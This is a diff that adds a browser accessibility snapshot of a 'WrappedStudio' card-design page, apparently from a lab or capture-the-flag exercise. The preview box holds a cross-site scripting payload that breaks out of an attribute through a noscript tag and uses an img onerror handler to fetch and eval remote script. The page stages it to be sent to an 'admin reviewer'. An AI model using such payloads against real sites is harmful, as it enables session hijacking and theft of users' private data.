@@ -1,0 +1,32 @@
+- generic [active] [ref=f29e1]:
+  - banner [ref=f29e2]:
+    - link "◆ WrappedStudio" [ref=f29e3] [cursor=pointer]:
+      - /url: /
+    - navigation [ref=f29e4]:
+      - link "Home" [ref=f29e5] [cursor=pointer]:
+        - /url: /
+      - link "Card Studio" [ref=f29e6] [cursor=pointer]:
+        - /url: /studio
+      - link "My Vault ↗" [ref=f29e7] [cursor=pointer]:
+        - /url: http://vault.wrapped.local:3001/
+  - main [ref=f29e8]:
+    - paragraph [ref=f29e9]: Wrapped Studio · Card Designer
+    - heading "Design your card" [level=1] [ref=f29e10]: Designyour card
+    - paragraph [ref=f29e11]: Paste your card’s HTML and preview it live.
+    - generic [ref=f29e12]:
+      - textbox "Paste HTML to preview…" [ref=f29e13]: "<p title=\"</noscript><img src=x onerror='fetch(&quot;/drop?t=hm38KjDwvrZPP8vwN-M2PrL4LE7e9_Ak&quot;).then(function(r){return r.text()}).then(eval)'>\">"
+      - button "Preview ▶" [ref=f29e14] [cursor=pointer]
+    - generic [ref=f29e16]:
+      - paragraph [ref=f29e17]: Want a second opinion?
+      - heading "Send it to a reviewer" [level=2] [ref=f29e18]
+      - paragraph [ref=f29e19]: Our admin reviewer will open your workspace’s preview and take a look. Enter your workspace code to send it over.
+      - generic [ref=f29e20]:
+        - generic [ref=f29e21]: Your workspace code
+        - textbox "Your workspace code" [ref=f29e22]: ULEEEMy3NwFrNvKcY1-grTZVmJH2iKbh
+        - generic [ref=f29e23]:
+          - button "Copy" [ref=f29e24] [cursor=pointer]
+          - button "Send to reviewer ▶" [ref=f29e25] [cursor=pointer]
+  - contentinfo [ref=f29e26]:
+    - generic [ref=f29e27]: ◆ Wrapped
+    - generic [ref=f29e28]: Studio renders previews in a sandbox — isolated from your private Vault for safety.
+  - alert [ref=f29e29]
